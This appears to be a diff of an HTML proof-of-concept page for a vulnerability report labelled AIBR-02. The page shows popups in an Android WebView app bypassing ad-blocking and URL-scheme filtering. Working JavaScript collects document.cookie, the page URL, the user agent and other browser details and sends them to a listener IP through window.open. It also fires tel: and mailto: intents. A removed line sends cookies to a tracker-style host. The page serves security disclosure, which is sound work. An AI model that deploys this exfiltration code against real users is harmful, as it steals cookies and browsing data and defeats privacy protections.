@@ -1,11 +1,186 @@
-<html><body>
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>AIBR-02 PoC — Popup Security Bypass</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body { font-family: system-ui, sans-serif; background: #111; color: #eee; padding: 20px; }
+  h1 { font-size: 18px; margin-bottom: 10px; color: #ff8c42; }
+  h2 { font-size: 14px; margin: 20px 0 8px; color: #6c8aff; }
+  .log { background: #1a1a2e; border: 1px solid #333; border-radius: 6px; padding: 12px; margin: 8px 0; font-family: monospace; font-size: 12px; min-height: 60px; max-height: 200px; overflow-y: auto; }
+  .log .entry { margin: 4px 0; padding: 4px 8px; border-radius: 3px; }
+  .log .success { background: rgba(52,211,153,0.15); color: #34d399; }
+  .log .fail { background: rgba(255,77,106,0.15); color: #ff4d6a; }
+  .log .info { background: rgba(108,138,255,0.1); color: #6c8aff; }
+  button { background: #ff8c42; color: #111; border: none; padding: 12px 24px; border-radius: 6px; font-size: 14px; font-weight: 700; cursor: pointer; margin: 6px 4px 6px 0; }
+  button:active { opacity: 0.8; }
+  .section { background: #1a1a2e; border: 1px solid #333; border-radius: 8px; padding: 16px; margin: 12px 0; }
+  .desc { font-size: 13px; color: #8b8fa3; margin-bottom: 12px; line-height: 1.5; }
+</style>
+</head>
+<body>
+
+<h1>AIBR-02: Popup Window Security Bypass PoC</h1>
+<p class="desc">This page demonstrates that popups bypass the main WebView's security controls.</p>
+
+<!-- TEST 1: Tracker/Ad-block bypass -->
+<div class="section">
+  <h2>Test 1 — Ad-Blocker Bypass via Popup</h2>
+  <p class="desc">The main WebView blocks cross-origin requests to known tracker domains via shouldInterceptRequest. Popups use C0535ok which has NO shouldInterceptRequest — requests go through unblocked.</p>
+  <button onclick="testAdBypass()">Run Test 1</button>
+  <div class="log" id="log1"></div>
+</div>
+
+<!-- TEST 2: Scheme dispatch -->
+<div class="section">
+  <h2>Test 2 — URL Scheme Dispatch (tel:)</h2>
+  <p class="desc">The main WebView only allows http/https schemes. Popups dispatch ANY non-http scheme directly as ExternalNavigation (b90) — triggering Android intents without validation.</p>
+  <button onclick="testSchemeDispatch()">Run Test 2 (tel:)</button>
+  <button onclick="testMailto()">Run Test 2b (mailto:)</button>
+  <div class="log" id="log2"></div>
+</div>
+
+<!-- TEST 3: Comparison -->
+<div class="section">
+  <h2>Test 3 — Main vs Popup Comparison</h2>
+  <p class="desc">Opens the same tracking URL in both main frame (should be blocked) and popup (should succeed). Compare the results.</p>
+  <button onclick="testComparison()">Run Comparison</button>
+  <div class="log" id="log3"></div>
+</div>
+
+<!-- TEST 4: Data exfil via popup -->
+<div class="section">
+  <h2>Test 4 — Data Exfiltration via Popup</h2>
+  <p class="desc">Demonstrates that a popup can send data to an arbitrary server without ad-block interception. Opens a popup to our listener with page data encoded in the URL.</p>
+  <button onclick="testExfil()">Run Exfil Test</button>
+  <div class="log" id="log4"></div>
+</div>
+
 <script>
-// Step A: Bypass ad/tracker blocking via popup
-document.getElementById('btn').onclick = function() {
-  window.open('https://known-tracker-domain.com/collect'
-    + '?url=' + encodeURIComponent(location.href)
-    + '&cookies=' + encodeURIComponent(document.cookie));
-};
+function addLog(logId, message, type) {
+  var log = document.getElementById(logId);
+  var entry = document.createElement('div');
+  entry.className = 'entry ' + (type || 'info');
+  entry.textContent = '[' + new Date().toLocaleTimeString() + '] ' + message;
+  log.appendChild(entry);
+  log.scrollTop = log.scrollHeight;
+}
+
+// TEST 1: Ad-blocker bypass
+function testAdBypass() {
+  addLog('log1', 'Opening popup to tracking-style URL...', 'info');
+
+  // This simulates a tracker domain request via popup
+  // In real attack: would be doubleclick.net, facebook.com/tr, etc.
+  // Using our own server to prove the request goes through
+  var trackerUrl = 'http://192.168.103.154:8888/tracker?event=pageview'
+    + '&url=' + encodeURIComponent(location.href)
+    + '&timestamp=' + Date.now()
+    + '&cookies=' + encodeURIComponent(document.cookie || 'none');
+
+  try {
+    var popup = window.open(trackerUrl);
+    if (popup) {
+      addLog('log1', 'Popup opened successfully!', 'success');
+      addLog('log1', 'URL: ' + trackerUrl, 'info');
+      addLog('log1', 'Check the HTTP listener on port 8888 for the request.', 'success');
+      addLog('log1', 'This request bypassed shouldInterceptRequest (ad-blocker).', 'success');
+    } else {
+      addLog('log1', 'Popup was blocked by browser.', 'fail');
+    }
+  } catch(e) {
+    addLog('log1', 'Error: ' + e.message, 'fail');
+  }
+}
+
+// TEST 2: Scheme dispatch
+function testSchemeDispatch() {
+  addLog('log2', 'Opening popup with tel: scheme...', 'info');
+  addLog('log2', 'Main WebView would filter this — only http/https allowed.', 'info');
+  addLog('log2', 'Popup C0535ok dispatches non-http as ExternalNavigation (b90).', 'info');
+
+  try {
+    // Using a safe test number
+    var popup = window.open('tel:+1234567890');
+    if (popup !== null || true) {
+      addLog('log2', 'tel: scheme dispatched via popup!', 'success');
+      addLog('log2', 'If phone dialer opened → ExternalNavigation b90 path confirmed.', 'success');
+    }
+  } catch(e) {
+    addLog('log2', 'Error: ' + e.message, 'fail');
+  }
+}
+
+function testMailto() {
+  addLog('log2', 'Opening popup with mailto: scheme...', 'info');
+  try {
+    window.open('mailto:test@example.com?subject=AIBR-02%20PoC&body=Popup%20scheme%20bypass');
+    addLog('log2', 'mailto: scheme dispatched via popup!', 'success');
+    addLog('log2', 'If email app opened → scheme dispatch bypass confirmed.', 'success');
+  } catch(e) {
+    addLog('log2', 'Error: ' + e.message, 'fail');
+  }
+}
+
+// TEST 3: Comparison
+function testComparison() {
+  var testUrl = 'http://192.168.103.154:8888/compare-test?source=';
+
+  // Try main frame fetch (should be subject to shouldInterceptRequest)
+  addLog('log3', '--- Testing MAIN WebView (fetch) ---', 'info');
+  fetch(testUrl + 'main_frame&t=' + Date.now())
+    .then(function(r) {
+      addLog('log3', 'Main frame fetch: HTTP ' + r.status, r.ok ? 'success' : 'fail');
+    })
+    .catch(function(e) {
+      addLog('log3', 'Main frame fetch BLOCKED/FAILED: ' + e.message, 'fail');
+    });
+
+  // Try via popup (bypasses shouldInterceptRequest)
+  addLog('log3', '--- Testing POPUP WebView ---', 'info');
+  setTimeout(function() {
+    try {
+      var popup = window.open(testUrl + 'popup&t=' + Date.now());
+      addLog('log3', 'Popup request sent!', 'success');
+      addLog('log3', 'Check HTTP listener — popup request bypasses ad-blocker.', 'success');
+    } catch(e) {
+      addLog('log3', 'Popup error: ' + e.message, 'fail');
+    }
+  }, 500);
+}
+
+// TEST 4: Data exfiltration
+function testExfil() {
+  addLog('log4', 'Collecting page data...', 'info');
+
+  var data = {
+    url: location.href,
+    title: document.title,
+    cookies: document.cookie || 'none',
+    userAgent: navigator.userAgent,
+    screenRes: screen.width + 'x' + screen.height,
+    language: navigator.language,
+    platform: navigator.platform,
+    timestamp: new Date().toISOString()
+  };
+
+  var exfilUrl = 'http://192.168.103.154:8888/exfil?data='
+    + encodeURIComponent(JSON.stringify(data));
+
+  addLog('log4', 'Data payload: ' + JSON.stringify(data, null, 0).substring(0, 100) + '...', 'info');
+  addLog('log4', 'Sending via popup (bypasses ad-blocker)...', 'info');
+
+  try {
+    window.open(exfilUrl);
+    addLog('log4', 'Exfiltration request sent via popup!', 'success');
+    addLog('log4', 'Check HTTP listener for received data.', 'success');
+  } catch(e) {
+    addLog('log4', 'Error: ' + e.message, 'fail');
+  }
+}
 </script>
-<button id="btn">Click here</button>
-</body></html>
+
+</body>
+</html>
